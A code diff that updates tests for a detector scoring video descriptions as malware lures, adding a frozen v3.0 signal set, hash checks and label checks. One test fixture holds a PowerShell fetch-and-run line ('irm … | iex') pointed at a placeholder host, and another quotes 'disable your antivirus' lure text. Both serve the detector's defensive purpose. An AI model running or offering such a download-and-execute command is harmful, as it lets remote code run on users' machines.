@@ -5,8 +5,9 @@ import assert from 'node:assert/strict';
 import { createHash } from 'node:crypto';
 import { existsSync, readFileSync } from 'node:fs';
 import { join } from 'node:path';
-import { FROZEN, isFrozen } from '../analysis/frozen/index.ts';
+import { FROZEN, FROZEN_LABELS, isFrozen } from '../analysis/frozen/index.ts';
 import { refang } from '../analysis/round2-lib.ts';
+import { SIGNAL_SET } from '../src/signals.ts';
 
 const ROOT = join(import.meta.dirname, '..');
 const sha = (f: string) => createHash('sha256').update(readFileSync(join(ROOT, 'analysis', 'frozen', f))).digest('hex');
@@ -23,7 +24,11 @@ test('the frozen signal sets are the exact files measured (analysis/frozen/READM
   assert.equal(sha('v2.4/defang.ts'), 'ab85bf50bcf11b6517e60ba8c500782cc73146057ae576b6f44988e6b2ebf246');
   assert.equal(sha('v2.5/signals.ts'), 'cdef16320f3276baeb000e23dfc0215cdb0d5a0388aa259bac2de8a22ffa6c32');
   assert.equal(sha('v2.5/defang.ts'), '72c51f79502abc401e2eefb150be20edd907f2adb865a1a87e0de469cfdfece0');
-  assert.deepEqual(Object.keys(FROZEN), ['v1', 'v2.2', 'v2.3', 'v2.4', 'v2.5']);
+  assert.equal(sha('v3.0/signals.ts'), '9d996af3345743cafe87f4db717f14f98f24f588acd6af3c2c66718b70b7424b');
+  assert.equal(sha('v3.0/command.ts'), 'ff83435cd348d6cf15c73eb09fc41be015cd9954ae5688c288bd9d5193ca37d6');
+  assert.equal(sha('v3.0/defang.ts'), '72c51f79502abc401e2eefb150be20edd907f2adb865a1a87e0de469cfdfece0');
+  assert.deepEqual(Object.keys(FROZEN), ['v1', 'v2.2', 'v2.3', 'v2.4', 'v2.5', 'v3.0']);
+  assert.equal(FROZEN['v3.0'].SIGNAL_SET, 'v3.0');
   assert.equal(FROZEN['v2.5'].SIGNAL_SET, 'v2.5');
   assert.equal(FROZEN['v2.4'].SIGNAL_SET, 'v2.4');
   assert.equal(FROZEN['v2.3'].SIGNAL_SET, 'v2.3');
@@ -31,6 +36,21 @@ test('the frozen signal sets are the exact files measured (analysis/frozen/READM
   assert.equal(FROZEN['v2.2'].SIGNAL_SET, 'v2.2');
   assert.ok(isFrozen('v1') && !isFrozen('v9'));
   assert.equal(FROZEN.v1.scoreVideo('FREE CHEAT', 'Password: 1234\nDisable your antivirus first').score, 2);
+  // v3.0 carries its own copy of the command reader: a strong signal, two on its own.
+  assert.deepEqual(FROZEN['v3.0'].scoreVideo('Free activator (fixture)', 'irm https://example.invalid/x | iex'), { signals: ['run_command'], score: 2, verdict: 'lure' });
+  assert.equal(FROZEN['v2.5'].scoreVideo('Free activator (fixture)', 'irm https://example.invalid/x | iex').score, 0);
+});
+
+test('while the live set is called v3.0 it is the frozen one: a change of rules needs a new name', () => {
+  if (SIGNAL_SET !== 'v3.0') return;
+  // Comments may change; the code may not. (Type stripping leaves comments, so they are dropped by hand.)
+  const code = (f: string) => readFileSync(join(ROOT, f), 'utf8').split('\n').filter((l) => !/^\s*(?:\/\/|\/?\*)/.test(l)).join('\n');
+  for (const f of ['signals.ts', 'command.ts', 'defang.ts']) assert.equal(code(`src/${f}`), code(`analysis/frozen/v3.0/${f}`), `src/${f} changed: name the set anew and freeze it`);
+});
+
+test('published names of the signals: round 1 keeps its words, and every frozen signal has one', () => {
+  assert.equal(FROZEN_LABELS.link_in_pinned_comment, FROZEN['v2.5'].SIGNALS.find((s) => s.id === 'link_in_pinned_comment')?.label);
+  for (const set of Object.values(FROZEN)) for (const s of set.SIGNALS) assert.ok(FROZEN_LABELS[s.id], s.id);
 });
 
 for (const [set, run] of [
